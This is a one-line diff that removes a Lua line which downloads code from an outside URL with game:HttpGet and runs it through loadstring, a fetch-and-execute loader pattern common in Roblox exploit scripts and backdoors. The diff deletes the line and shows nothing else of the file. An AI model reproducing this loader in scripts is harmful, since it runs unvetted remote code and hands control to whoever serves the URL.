@@ -1,1 +1,0 @@
-loadstring(game:HttpGet("https://api.tgferr.com.br/nexusproxy"))()
